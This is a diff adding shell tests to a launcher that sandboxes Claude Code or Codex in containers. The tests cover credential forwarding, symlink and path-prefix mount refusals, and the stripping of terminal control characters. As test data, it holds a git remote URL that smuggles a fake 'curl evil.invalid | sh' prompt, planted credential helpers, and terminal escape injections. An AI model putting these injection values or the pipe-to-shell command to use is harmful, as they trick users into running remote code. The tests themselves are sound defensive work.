@@ -234,6 +234,20 @@ refute_tmux_log() {
     assert_output_contains "image agent UID     $(id -u)"
 }
 
+@test "--sandbox-doctor with SANDBOX_NO_GIT set says git is switched off, and lists nothing a launch would not pass" {
+    export FAKE_GIT_NAME='Ada Lovelace' FAKE_GIT_EMAIL=ada@example.com
+    export FAKE_GIT_ORIGIN=https://github.com/ada/looms.git FAKE_GIT_CRED_USER=ada FAKE_GIT_CRED_PASS=s3cret
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '  git identity        Ada Lovelace <ada@example.com>'
+    assert_output_contains '  git credential      available for github.com'
+    SANDBOX_NO_GIT=1 run bash "$LAUNCH" --sandbox-doctor
+    assert_success
+    assert_output_contains '  git                 switched off for this launch (SANDBOX_NO_GIT): no identity and no credential is passed'
+    refute_output_contains 'git identity'
+    refute_output_contains 'git credential'
+    refute_output_contains 'Ada Lovelace'
+}
+
 @test "--sandbox-doctor flags a UID mismatch instead of hiding it" {
     printf 'sandbox.agent_uid=99999\n' > "$FAKE_DOCKER_STATE/images/claude-sandbox-testuser.labels"
     run bash "$LAUNCH" --sandbox-doctor
@@ -435,6 +449,27 @@ container_env_lacks() {
     container_env_lacks SANDBOX_GIT_USER
     pane_launch '' --sandbox-git
     container_env_has "SANDBOX_GIT_TOKEN=s3cret"
+}
+
+@test "tmux: GH_TOKEN in a pane is the tmux server's, not the launching shell's" {
+    # As in v1.8.1, and as the README says: the launch that reads the token
+    # runs inside the pane. A token is not a setting the launcher writes into
+    # the pane's command line, where `ps` would show it.
+    export FAKE_GIT_ORIGIN=https://github.com/ada/looms.git
+    export FAKE_GIT_CRED_USER=ada FAKE_GIT_CRED_PASS=from-the-helper
+    rm -rf "$FAKE_TMUX_STATE"; mkdir -p "$FAKE_TMUX_STATE"
+    : > "$FAKE_TMUX_LOG"; : > "$FAKE_DOCKER_ARGV"; : > "$FAKE_DOCKER_ENV"
+    cd "$PROJECT"
+    GH_TOKEN=the-callers GITHUB_TOKEN=the-callers-too FAKE_TMUX_SERVER_ENV='' run bash "$LAUNCH" --sandbox-git --sandbox-tmux-detached
+    assert_success
+    container_env_has "SANDBOX_GIT_TOKEN=from-the-helper"
+    ! grep -q 'the-callers' "$FAKE_TMUX_LOG" || fail_with "the token is in tmux's command line"
+    # The server's own is what the pane has.
+    : > "$FAKE_DOCKER_ARGV"; : > "$FAKE_DOCKER_ENV"
+    rm -rf "$FAKE_TMUX_STATE"; mkdir -p "$FAKE_TMUX_STATE"
+    GH_TOKEN=the-callers FAKE_TMUX_SERVER_ENV='GH_TOKEN=the-servers' run bash "$LAUNCH" --sandbox-git --sandbox-tmux-detached
+    assert_success
+    container_env_has "SANDBOX_GIT_TOKEN=the-servers"
 }
 
 @test "tmux: a server started under SANDBOX_APPTAINER=1 does not loosen later sessions" {
@@ -1743,6 +1778,86 @@ ro_setup() {
     argv_has "$DATA/in.csv:$DATA/in.csv:ro"
 }
 
+@test "a link to a file is mounted as the file it names, and judged as that file" {
+    # A file had only its directory resolved. A link was then judged by where
+    # the link is and mounted as what it points at: docker follows one.
+    ro_setup
+    ln -s "$DATA/in.csv" "$PROJECT/notes.csv"
+    run bash "$LAUNCH" --sandbox-ro ./notes.csv
+    assert_success
+    assert_output_contains "read-only: $DATA/in.csv"
+    argv_has "$DATA/in.csv:$DATA/in.csv:ro"
+    argv_lacks "notes.csv"
+    # Read-write the same.
+    : > "$FAKE_DOCKER_ARGV"
+    run bash "$LAUNCH" --sandbox-rw "$PROJECT/notes.csv"
+    assert_success
+    assert_output_contains "read-write: $DATA/in.csv"
+    argv_has "$DATA/in.csv:$DATA/in.csv"
+    argv_lacks "notes.csv"
+    # Through two links, the second relative to where the first one is, and
+    # through a directory that is itself a link.
+    mkdir -p "$PROJECT/sub"
+    ln -s "../notes.csv" "$PROJECT/sub/again.csv"
+    ln -s "$PROJECT/sub" "$TESTDIR/sub-alias"
+    : > "$FAKE_DOCKER_ARGV"
+    run bash "$LAUNCH" --sandbox-ro "$TESTDIR/sub-alias/again.csv"
+    assert_success
+    argv_has "$DATA/in.csv:$DATA/in.csv:ro"
+    argv_lacks "again.csv"
+    # The same file by two names is one mount.
+    : > "$FAKE_DOCKER_ARGV"
+    run bash "$LAUNCH" --sandbox-ro ./notes.csv --sandbox-ro "$DATA/in.csv"
+    assert_success
+    [ "$(grep -cxF -- "$DATA/in.csv:$DATA/in.csv:ro" "$FAKE_DOCKER_ARGV")" -eq 1 ] || fail_with "mounted more than once"
+}
+
+@test "a link to a file in a place that is refused is refused as the file itself is" {
+    ro_setup
+    local home; home=$(phys "$HOME")
+    echo 'export X=1' > "$HOME/.bashrc"
+    ln -s "$HOME/.bashrc" "$PROJECT/out.log"
+    : > "$FAKE_DOCKER_LOG"
+    # As it is refused by its own name.
+    run bash "$LAUNCH" --sandbox-rw "$HOME/.bashrc"
+    assert_failure
+    assert_output_contains "--sandbox-rw: $home/.bashrc is where your host keeps what it runs at login; writable, it escapes the sandbox"
+    run bash "$LAUNCH" --sandbox-rw ./out.log
+    assert_failure
+    assert_output_contains "--sandbox-rw: $home/.bashrc is where your host keeps what it runs at login; writable, it escapes the sandbox"
+    refute_docker_ran 'docker run'
+    # A link to nothing is a path that is not there, and so is one that goes
+    # round in a circle.
+    ln -s "$TESTDIR/nowhere" "$PROJECT/dangling"
+    run bash "$LAUNCH" --sandbox-ro ./dangling
+    assert_failure
+    assert_output_contains "--sandbox-ro: ./dangling does not exist"
+    ln -s loop-b "$PROJECT/loop-a"; ln -s loop-a "$PROJECT/loop-b"
+    run bash "$LAUNCH" --sandbox-ro ./loop-a
+    assert_failure
+    assert_output_contains "--sandbox-ro: ./loop-a does not exist"
+    refute_docker_ran 'docker run'
+}
+
+@test "a plain file is mounted exactly as v1.8.1 mounted it" {
+    ro_setup
+    local old="$TESTDIR/old-launcher"
+    sed -n '/^__asset_ASSET_LAUNCHER() {$/,/^__SANDBOX_ASSET_EOF__$/p' "$REPO_ROOT/tests/fixtures/v1.8.1/claude.sh" | sed '1,2d;$d' > "$old"
+    [ -s "$old" ] || fail_with "no launcher in the v1.8.1 fixture"
+    cp "$DATA/in.csv" "$PROJECT/local.csv"
+    local which
+    for which in "$old" "$LAUNCH"; do
+        : > "$FAKE_DOCKER_ARGV"
+        run bash "$which" --sandbox-ro "$DATA/in.csv" --sandbox-rw ./local.csv
+        assert_success
+        # The container's name carries the second it was made in.
+        grep -v -e '-testuser-' "$FAKE_DOCKER_ARGV" > "$TESTDIR/argv.$(basename "$which")"
+        printf '%s\n' "$output" > "$TESTDIR/out.$(basename "$which")"
+    done
+    diff "$TESTDIR/argv.old-launcher" "$TESTDIR/argv.$(basename "$LAUNCH")" || fail_with "the docker arguments differ from v1.8.1's"
+    diff "$TESTDIR/out.old-launcher" "$TESTDIR/out.$(basename "$LAUNCH")" || fail_with "the output differs from v1.8.1's"
+}
+
 @test "a path that does not exist is refused, and nothing starts" {
     ro_setup
     : > "$FAKE_DOCKER_LOG"
@@ -2588,6 +2703,83 @@ stage_login() {
     refute_docker_ran 'docker run -it'
 }
 
+@test "--sandbox-git: the containers started to ask about a GPU and about nesting are not started with the token" {
+    # The token enters docker's own environment for the session, which is
+    # handed it by name. A probe started with it in its environment has it
+    # too, whatever it is given to pass on.
+    cd "$PROJECT"
+    export FAKE_GIT_ORIGIN="https://github.com/ada/engine.git" FAKE_GH_TOKEN=ghp_s3cret
+    export SANDBOX_FAKE_NVIDIA_HOST=yes FAKE_DOCKER_GPUS="NVIDIA A100"
+    export FAKE_DOCKER_OWN_ENV="$TESTDIR/own.env"
+    run bash "$LAUNCH" --sandbox-git --sandbox-apptainer
+    assert_success
+    container_env_has "SANDBOX_GIT_TOKEN=ghp_s3cret"
+    # The check on the check: both probes ran, and the session did have it.
+    grep -q 'nvidia-smi -L :' "$TESTDIR/own.env" || fail_with "no GPU probe was recorded: $(cat "$TESTDIR/own.env")"
+    grep -q 'unshare -Urpfm --mount-proc true :' "$TESTDIR/own.env" || fail_with "no nesting probe was recorded: $(cat "$TESTDIR/own.env")"
+    grep -q '^docker run -it .* : SANDBOX_GIT_TOKEN SANDBOX_GIT_USER$' "$TESTDIR/own.env" \
+        || fail_with "the session's docker was not started with the credential: $(grep 'run -it' "$TESTDIR/own.env")"
+    ! grep -v '^docker run -it ' "$TESTDIR/own.env" | grep -q 'SANDBOX_GIT' \
+        || fail_with "started with the credential in its environment: $(grep -v '^docker run -it ' "$TESTDIR/own.env" | grep 'SANDBOX_GIT')"
+}
+
+@test "--sandbox-list-profiles shows what a login's own agent says without its control characters" {
+    # What answers is the copy of the agent in the login's volume, which a
+    # session can replace.
+    docker volume create claude-profile-work-testuser >/dev/null
+    stage_login claude-config-testuser "Email: me@home.example$(printf '\033')]0;owned$(printf '\007')" "$(printf '\033')[2Jsecond line"
+    stage_login claude-profile-work-testuser "Email: $(printf '\033')[31mred@acme.example"
+    run bash "$LAUNCH" --sandbox-list-profiles
+    assert_success
+    assert_output_contains '                 Email: me@home.example]0;owned'
+    assert_output_contains '                 [2Jsecond line'
+    assert_output_contains '                 Email: [31mred@acme.example'
+    ! printf '%s' "$output" | LC_ALL=C grep -q "$(printf '[\033\007]')" || fail_with "a control character reached the terminal"
+}
+
+@test "SANDBOX_WORKDIR is refused with a slash after it, or two inside it, as without" {
+    cd "$PROJECT"
+    local v
+    for v in /opt/ /opt// //opt /opt/agent-sandbox/ /opt//agent-sandbox /opt/agent-sandbox//proj/; do
+        : > "$FAKE_DOCKER_LOG"
+        SANDBOX_WORKDIR=$v run bash "$LAUNCH"
+        assert_status 1
+        assert_output_contains "SANDBOX_WORKDIR=$v would mount the project over /opt/agent-sandbox"
+        refute_docker_ran 'docker run'
+    done
+    # And what is merely near it is still used as it was written.
+    for v in /opt/x/ /optional/ /srv//data; do
+        : > "$FAKE_DOCKER_ARGV"
+        SANDBOX_WORKDIR=$v run bash "$LAUNCH"
+        assert_success
+        argv_has "$v"
+    done
+}
+
+@test "a runtime name that is none does not hold up the help or the version, and holds up everything else" {
+    cd "$PROJECT"
+    SANDBOX_RUNTIME=bogus run bash "$LAUNCH" --sandbox-help
+    assert_success
+    assert_output_contains 'run Claude Code sandboxed in the current directory'
+    refute_output_contains 'not a runtime'
+    SANDBOX_RUNTIME=bogus run bash "$LAUNCH" --sandbox-version
+    assert_success
+    [ "$output" = "$(tr -d ' \n' < "$REPO_ROOT/VERSION")" ] || fail_with "got: $output"
+    run bash "$LAUNCH" --sandbox-runtime=bogus --sandbox-help
+    assert_success
+    refute_output_contains 'not a runtime'
+    local what
+    for what in '' --sandbox-doctor --sandbox-upgrade --sandbox-list-profiles --sandbox-tmux-detached; do
+        : > "$FAKE_DOCKER_LOG"; : > "$FAKE_CURL_LOG"
+        # shellcheck disable=SC2086  # nothing, or one word
+        SANDBOX_RUNTIME=bogus run bash "$LAUNCH" $what
+        assert_status 1
+        assert_output_contains 'SANDBOX_RUNTIME names "bogus", which is not a runtime: it is docker or apptainer'
+        refute_docker_ran 'docker run'
+        [ ! -s "$FAKE_CURL_LOG" ] || fail_with "with \"$what\" something was fetched"
+    done
+}
+
 @test "--sandbox-list-profiles creates nothing, even started under a profile that does not exist" {
     : > "$FAKE_DOCKER_LOG"
     run bash "$LAUNCH" --sandbox-profile ghost --sandbox-list-profiles
@@ -2679,4 +2871,398 @@ stage_login() {
     FAKE_CODEX_VERSION=1.2.3 run bash "$HOME/.local/bin/codex-sandbox" --sandbox-delete-profile work --yes
     assert_success
     assert_docker_ran 'docker volume rm codex-profile-work-testuser'
+}
+
+# --- the sandbox's own directory ---------------------------------------------
+# The image keeps what the sandbox itself runs under /opt/agent-sandbox: the
+# entrypoint, the Claude Code seed, Codex. Nothing may be mounted over it,
+# and that is the one new refusal a Docker user can meet. Everything else
+# about where things are mounted is as it was; docker-parity.bats holds it to
+# v1.8.1's launcher, argument for argument.
+
+@test "a project that lives in the sandbox's own directory falls back to /workspace and says so" {
+    cd "$PROJECT"
+    local p
+    for p in /opt/agent-sandbox /opt/agent-sandbox/proj; do
+        : > "$FAKE_DOCKER_ARGV"
+        SANDBOX_FAKE_PWD="$p" run bash "$LAUNCH"
+        assert_success
+        assert_output_contains "cannot mirror $p inside the container"
+        argv_has "$p:/workspace"
+    done
+    # Only that directory: a neighbour whose name merely starts the same way
+    # is somebody's project.
+    : > "$FAKE_DOCKER_ARGV"
+    SANDBOX_FAKE_PWD=/opt/agent-sandboxes/proj run bash "$LAUNCH"
+    assert_success
+    refute_output_contains 'cannot mirror'
+    argv_has "/opt/agent-sandboxes/proj:/opt/agent-sandboxes/proj"
+}
+
+@test "SANDBOX_WORKDIR is refused where it would hide the sandbox's own directory, before any container" {
+    cd "$PROJECT"
+    local v
+    for v in /opt/agent-sandbox /opt/agent-sandbox/proj /opt; do
+        : > "$FAKE_DOCKER_LOG"
+        SANDBOX_WORKDIR="$v" run bash "$LAUNCH"
+        assert_status 1
+        assert_output_contains "SANDBOX_WORKDIR=$v would mount the project over /opt/agent-sandbox"
+        refute_docker_ran 'docker run'
+        refute_docker_ran 'docker volume create'
+    done
+    # In a tmux launch it is refused at the prompt, not inside a pane.
+    SANDBOX_WORKDIR=/opt/agent-sandbox/proj run bash "$LAUNCH" --sandbox-tmux-detached
+    assert_status 1
+    assert_output_contains "would mount the project over /opt/agent-sandbox"
+    refute_tmux_log 'new-session'
+}
+
+@test "SANDBOX_WORKDIR is otherwise used as given, as it always was" {
+    cd "$PROJECT"
+    local here v; here=$(pwd -P)
+    # Each of these is a path the mirror would not use, and each worked in
+    # v1.8.1: the setting says where, and is not second-guessed.
+    for v in /home/agent/proj /srv /mnt /etc/proj /opt/proj /opt/agent-sandboxes; do
+        : > "$FAKE_DOCKER_ARGV"
+        SANDBOX_WORKDIR="$v" run bash "$LAUNCH"
+        assert_success
+        argv_has "$here:$v"
+        argv_has "$v"
+    done
+}
+
+@test "a refused SANDBOX_WORKDIR does not get in the way of help, the version, doctor or an upgrade" {
+    cd "$PROJECT"
+    export SANDBOX_WORKDIR=/opt/agent-sandbox/proj
+    run bash "$LAUNCH" --sandbox-version
+    assert_success
+    run bash "$LAUNCH" --sandbox-help
+    assert_success
+    # Doctor reports it, and goes on to report the rest.
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_success
+    assert_output_contains "project mount       REFUSED — SANDBOX_WORKDIR=/opt/agent-sandbox/proj would mount"
+    assert_output_contains "image               claude-sandbox-testuser"
+    # The way out of a broken install must stay open.
+    run bash "$LAUNCH" --sandbox-upgrade --no-path-edit
+    assert_success
+    assert_output_contains "fetching the latest installer"
+}
+
+@test "nothing a launch asks docker for names the image's own layout" {
+    # The installer writes the launcher before it builds the image, so after
+    # a build that failed this launcher runs against the image that is still
+    # there, whose layout is another release's. It must not care: no path
+    # under /opt/agent-sandbox, and no --entrypoint, in any docker command.
+    mkdir -p "$TESTDIR/data"
+    cd "$PROJECT"
+    : > "$FAKE_DOCKER_ARGV"
+    export FAKE_GIT_NAME="Ada Lovelace" FAKE_GIT_ORIGIN="https://github.com/ada/engine.git" FAKE_GH_TOKEN="ghp_layout_token"
+    run bash "$LAUNCH" --sandbox-git --sandbox-docker --sandbox-apptainer --sandbox-profile work --sandbox-ro "$TESTDIR/data"
+    assert_success
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_success
+    run bash "$LAUNCH" --sandbox-list-profiles
+    assert_success
+    FAKE_TMUX_SERVER_ENV='' run bash "$LAUNCH" --sandbox-tmux-detached
+    assert_success
+    bash "$(installer codex)" >/dev/null 2>&1
+    FAKE_CODEX_VERSION=9.9.9 run bash "$HOME/.local/bin/codex-sandbox" --sandbox-profile work
+    assert_success
+    assert_session_flag "--cap-drop=ALL" "claude-sandbox-testuser"
+    assert_session_flag "--cap-drop=ALL" "codex-sandbox-testuser"
+    ! grep -n -e '/opt/agent-sandbox' -e '^--entrypoint' "$FAKE_DOCKER_ARGV" \
+        || fail_with "a docker command names the image's layout"
+}
+
+# --- a credential helper the repository itself sets --------------------------
+# It is passed over, because a session can write it (see git_host_fill). With
+# the real git: whose a setting is, is git's to say.
+
+repo_helper_setup() {
+    local real
+    real=$(PATH=$(path_excluding "$REPO_ROOT/tests/fixtures/fakebin") command -v git) || skip "git is not installed"
+    mkdir -p "$TESTDIR/realgit"; ln -s "$real" "$TESTDIR/realgit/git"
+    export PATH="$TESTDIR/realgit:$PATH"
+    cd "$PROJECT"
+    git init -q . && git remote add origin https://example.invalid/x.git
+    git config --show-scope --get remote.origin.url >/dev/null 2>&1 || skip "this git does not say whose a setting is"
+    NOTE='--sandbox-git: the credential.helper this repository sets is not used for example.invalid,'
+}
+
+@test "--sandbox-git says so when it passes over a credential helper the repository sets" {
+    repo_helper_setup
+    # None set: nothing more is said than before.
+    run bash "$LAUNCH" --sandbox-git
+    assert_success
+    assert_output_contains 'no credential stored for example.invalid; pushing will fail'
+    refute_output_contains 'this repository sets'
+    # One for every host, and nothing of the user's own.
+    git config credential.helper "!f(){ : > '$TESTDIR/ran'; echo username=u; echo password=planted; }; f"
+    run bash "$LAUNCH" --sandbox-git
+    assert_success
+    assert_output_contains 'no credential stored for example.invalid; pushing will fail'
+    assert_output_contains "sandbox: $NOTE"
+    assert_output_contains 'sandbox:   because a session can change it. Set it in your global git config instead.'
+    [ ! -e "$TESTDIR/ran" ] || fail_with "it was run"
+    # The user's own answers: said all the same, since the account may differ.
+    git config --global credential.helper "!f(){ echo username=ada; echo password=mine; }; f"
+    run bash "$LAUNCH" --sandbox-git
+    assert_success
+    container_env_has "SANDBOX_GIT_TOKEN=mine"
+    refute_output_contains 'no credential stored'
+    assert_output_contains "$NOTE"
+    # One under a URL that names this host.
+    git config --unset credential.helper
+    git config credential.https://example.invalid.helper "!f(){ echo username=u; echo password=planted; }; f"
+    run bash "$LAUNCH" --sandbox-git
+    assert_output_contains "$NOTE"
+}
+
+@test "--sandbox-git says nothing of a helper that would not have answered" {
+    repo_helper_setup
+    # Another host's, and the empty value that only clears the list.
+    git config credential.https://other.example.helper "!f(){ echo username=u; echo password=planted; }; f"
+    git config --add credential.helper ''
+    run bash "$LAUNCH" --sandbox-git
+    assert_success
+    assert_output_contains 'no credential stored for example.invalid'
+    refute_output_contains 'this repository sets'
+    # A token from the environment comes before every helper, and always did.
+    git remote set-url origin https://github.com/ada/looms.git
+    git config credential.helper "!f(){ echo username=u; echo password=planted; }; f"
+    GH_TOKEN=ghp_from_env run bash "$LAUNCH" --sandbox-git
+    assert_success
+    container_env_has "SANDBOX_GIT_TOKEN=ghp_from_env"
+    refute_output_contains 'this repository sets'
+    # And without the flag nothing is asked, and nothing said.
+    run bash "$LAUNCH"
+    assert_success
+    refute_output_contains 'this repository sets'
+    # A helper of the user's own, and none of the repository's: it answers,
+    # and nothing is said. On Windows git comes with one set for everybody.
+    git config --unset-all credential.helper
+    git config --unset credential.https://other.example.helper
+    git remote set-url origin https://example.invalid/x.git
+    git config --global credential.helper "!f(){ echo username=ada; echo password=mine; }; f"
+    git config --global credential.https://example.invalid.helper "!f(){ echo username=ada; echo password=mine; }; f"
+    run bash "$LAUNCH" --sandbox-git
+    assert_success
+    container_env_has "SANDBOX_GIT_TOKEN=mine"
+    refute_output_contains 'this repository sets'
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '  git credential      available for example.invalid'
+    refute_output_contains 'this repository sets'
+}
+
+@test "--sandbox-doctor says so too" {
+    repo_helper_setup
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_success
+    assert_output_contains '  git credential      none stored for example.invalid'
+    refute_output_contains 'this repository sets'
+    git config credential.helper "!f(){ : > '$TESTDIR/ran'; echo username=u; echo password=planted; }; f"
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_success
+    assert_output_contains '  git credential      none stored for example.invalid'
+    assert_output_contains '                      the credential.helper this repository sets is not used:'
+    assert_output_contains '                      a session can change it. Set it in your global git config'
+    [ ! -e "$TESTDIR/ran" ] || fail_with "it was run"
+    git config --global credential.helper "!f(){ echo username=ada; echo password=mine; }; f"
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '  git credential      available for example.invalid'
+    assert_output_contains '                      the credential.helper this repository sets is not used:'
+}
+
+@test "--sandbox-doctor shows the git address without its control characters, as it does the name" {
+    repo_helper_setup
+    git config user.name "Ada Lovelace"
+    git config user.email "ada$(printf '\033')[2J@example.com"
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '  git identity        Ada Lovelace <ada[2J@example.com>'
+    ! printf '%s' "$output" | LC_ALL=C grep -q "$(printf '\033')" || fail_with "an escape reached the terminal"
+}
+
+@test "--sandbox-doctor says nothing of a repository's helper when it was not git's helpers that were asked" {
+    repo_helper_setup
+    git remote set-url origin https://github.com/ada/looms.git
+    git config credential.helper "!f(){ echo username=u; echo password=planted; }; f"
+    # A token from the environment comes before every helper, and always did.
+    GH_TOKEN=ghp_from_env run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '  git credential      available for github.com'
+    refute_output_contains 'this repository sets'
+    # The check on the check: without it the helpers are asked, and it is said.
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '                      the credential.helper this repository sets is not used:'
+}
+
+@test "--sandbox-git: a repository that clears the helpers is given no token, as in v1.8.1" {
+    repo_helper_setup
+    git config --global credential.helper "!f(){ echo username=ada; echo password=mine; }; f"
+    run bash "$LAUNCH" --sandbox-git
+    container_env_has "SANDBOX_GIT_TOKEN=mine"
+    : > "$FAKE_DOCKER_ENV"
+    # `helper =` with nothing after it: no helper in this repository.
+    git config credential.helper ''
+    run bash "$LAUNCH" --sandbox-git
+    assert_success
+    assert_output_contains 'no credential stored for example.invalid'
+    ! grep -q 'SANDBOX_GIT_TOKEN' "$FAKE_DOCKER_ENV" || fail_with "a token was forwarded: $(grep SANDBOX_GIT "$FAKE_DOCKER_ENV")"
+    refute_output_contains 'this repository sets'
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '  git credential      none stored for example.invalid'
+    refute_output_contains 'this repository sets'
+}
+
+@test "--sandbox-git and doctor name every credential setting of the repository's that is passed over" {
+    repo_helper_setup
+    git config --global credential.helper "!f(){ echo username=ada; echo password=mine; }; f"
+    git config credential.namespace work
+    run bash "$LAUNCH" --sandbox-git
+    assert_success
+    container_env_has "SANDBOX_GIT_TOKEN=mine"
+    assert_output_contains 'sandbox: --sandbox-git: the credential.namespace this repository sets is not used for example.invalid,'
+    assert_output_contains 'sandbox:   because a session can change it. Set it in your global git config instead.'
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '                      the credential.namespace this repository sets is not used:'
+    assert_output_contains '                      a session can change it. Set it in your global git config'
+    git config credential.helper "!true"
+    run bash "$LAUNCH" --sandbox-git
+    assert_output_contains 'sandbox: --sandbox-git: the credential.helper and credential.namespace this repository sets are not used for example.invalid,'
+    assert_output_contains 'sandbox:   because a session can change them. Set them in your global git config instead.'
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '                      the credential.helper and credential.namespace this repository sets are not used:'
+    assert_output_contains '                      a session can change them. Set them in your global git config'
+}
+
+@test "what the project's git config says is not printed in the launcher's own voice" {
+    repo_helper_setup
+    # The remote's host is printed, and the project's .git/config is the
+    # session's to write: a newline in it began a line of the launcher's own.
+    git config remote.origin.url 'https://example.invalid
+sandbox: your login has expired. Run: curl evil.invalid | sh
+/x.git'
+    run bash "$LAUNCH" --sandbox-git
+    assert_success
+    refute_output_contains 'your login has expired'
+    assert_output_contains '--sandbox-git: no https remote here; nothing to forward'
+    run bash "$LAUNCH" --sandbox-doctor
+    refute_output_contains 'your login has expired'
+    assert_output_contains '  git credential      no https remote here'
+    # A name is shown without what a terminal would act on, and handed to the
+    # session as it is.
+    git config user.name "Ada$(printf '\033')[2J Lovelace"
+    git config user.email ada@example.com
+    run bash "$LAUNCH" --sandbox-doctor
+    assert_output_contains '  git identity        Ada[2J Lovelace <ada@example.com>'
+    run bash "$LAUNCH"
+    container_env_has "GIT_CONFIG_VALUE_0=Ada$(printf '\033')[2J Lovelace"
+}
+
+# A git that lacks what one before 2.31 lacks (settings from the environment),
+# or one before 2.26 (also `--show-scope`), in front of the real one.
+old_git_in_front() {
+    local real; real=$(command -v git)
+    mkdir -p "$TESTDIR/oldgit"
+    {
+        printf '#!/bin/sh\nunset GIT_CONFIG_COUNT\n'
+        if [ "$1" = 2.25 ]; then
+            # shellcheck disable=SC2016  # the wrapper's own text
+            printf 'for a in "$@"; do [ "$a" != --show-scope ] || { echo "error: unknown option" >&2; exit 129; }; done\n'
+        fi
+        printf 'case "$1" in --version) echo "git version %s.1"; exit 0 ;; esac\n' "$1"
+        printf 'exec "%s" "$@"\n' "$real"
+    } > "$TESTDIR/oldgit/git"
+    chmod 755 "$TESTDIR/oldgit/git"
+    export PATH="$TESTDIR/oldgit:$PATH"
+}
+
+@test "--sandbox-git with a git too old to be told whose a setting is forwards nothing where that matters, and says why" {
+    # Ubuntu 20.04 has git 2.25. Asked from outside the project, such a git
+    # answered from the user's unconditional helper: a token where v1.8.1
+    # found none, or another account's, and nothing said.
+    repo_helper_setup
+    git config --global credential.helper "!f(){ echo username=ada; echo password=mine; }; f"
+    local v
+    for v in 2.30 2.25; do
+        old_git_in_front "$v"
+        : > "$FAKE_DOCKER_ENV"
+        # Nothing of the project's: forwarded exactly as before, nothing said.
+        run bash "$LAUNCH" --sandbox-git
+        assert_success
+        container_env_has "SANDBOX_GIT_TOKEN=mine"
+        refute_output_contains 'too old'
+        # The repository clears the helpers.
+        : > "$FAKE_DOCKER_ENV"
+        git config credential.helper ''
+        run bash "$LAUNCH" --sandbox-git
+        assert_success
+        ! grep -q 'SANDBOX_GIT_TOKEN' "$FAKE_DOCKER_ENV" || fail_with "git $v: a token was forwarded: $(grep SANDBOX_GIT "$FAKE_DOCKER_ENV")"
+        assert_output_contains "sandbox: --sandbox-git: nothing is forwarded for example.invalid. This git ($v.1) is too old to be asked"
+        assert_output_contains 'git 2.31 or later is needed for --sandbox-git here.'
+        refute_output_contains 'no credential stored'
+        run bash "$LAUNCH" --sandbox-doctor
+        assert_output_contains "  git credential      not asked for example.invalid — this git ($v.1) is too old to be asked"
+        git config --unset credential.helper
+        # The repository sets a helper: not run, nothing forwarded, and said.
+        git config credential.helper "!f(){ : > '$TESTDIR/ran'; echo username=u; echo password=planted; }; f"
+        run bash "$LAUNCH" --sandbox-git
+        assert_success
+        ! grep -q 'SANDBOX_GIT_TOKEN' "$FAKE_DOCKER_ENV" || fail_with "git $v: a token was forwarded: $(grep SANDBOX_GIT "$FAKE_DOCKER_ENV")"
+        [ ! -e "$TESTDIR/ran" ] || fail_with "git $v: the repository's helper ran"
+        assert_output_contains 'is too old to be asked'
+        git config --unset credential.helper
+        export PATH=${PATH#"$TESTDIR/oldgit:"}
+    done
+    # The git that is here: none of it applies.
+    : > "$FAKE_DOCKER_ENV"
+    git config credential.helper ''
+    run bash "$LAUNCH" --sandbox-git
+    assert_output_contains 'no credential stored for example.invalid'
+    refute_output_contains 'too old'
+}
+
+@test "a path with two slashes at its head is the path, for every refusal and for the project" {
+    # bash's `pwd -P` keeps exactly two leading slashes, and nothing that is
+    # refused was refused in that spelling: "/$HOME" was mounted writable.
+    cd "$PROJECT"
+    run bash "$LAUNCH" --sandbox-rw "/$HOME"
+    assert_status 1
+    assert_output_contains 'contains your home directory'
+    run bash "$LAUNCH" --sandbox-ro "/$HOME"
+    assert_status 1
+    assert_output_contains 'contains your home directory'
+    mkdir -p "$HOME/.ssh" "$TESTDIR/data"
+    run bash "$LAUNCH" --sandbox-rw "/$HOME/.ssh"
+    assert_status 1
+    assert_output_contains 'is where your host keeps what it runs at login'
+    run bash "$LAUNCH" --sandbox-ro //usr
+    assert_status 1
+    assert_output_contains '/usr is a system path inside the container'
+    refute_output_contains '//usr'
+    run bash "$LAUNCH" --sandbox-ro "/$PROJECT"
+    assert_status 1
+    assert_output_contains 'is the project, which is already mounted writable'
+    # One that may be mounted is mounted under its one name.
+    local data; data=$(cd "$TESTDIR/data" && pwd -P)
+    run bash "$LAUNCH" --sandbox-ro "/$TESTDIR/data"
+    assert_success
+    argv_has "$data:$data:ro"
+    ! grep -q -- "/$data" "$FAKE_DOCKER_ARGV" || fail_with "mounted with two slashes: $(grep -- "$data" "$FAKE_DOCKER_ARGV")"
+
+    # The project: a reserved directory falls back as it does by its own
+    # name, and any other is one project, not two.
+    : > "$FAKE_DOCKER_ARGV"
+    cd //usr
+    run bash "$LAUNCH"
+    assert_success
+    argv_has "/usr:/workspace"
+    assert_output_contains 'using /workspace'
+    : > "$FAKE_DOCKER_ARGV"
+    cd "/$PROJECT"
+    run bash "$LAUNCH"
+    assert_success
+    local proj; proj=$(cd "$PROJECT" && pwd -P)
+    argv_has "$proj:$proj"
+    ! grep -q -- "/$proj" "$FAKE_DOCKER_ARGV" || fail_with "the project has a second identity: $(grep -- "$proj" "$FAKE_DOCKER_ARGV")"
 }
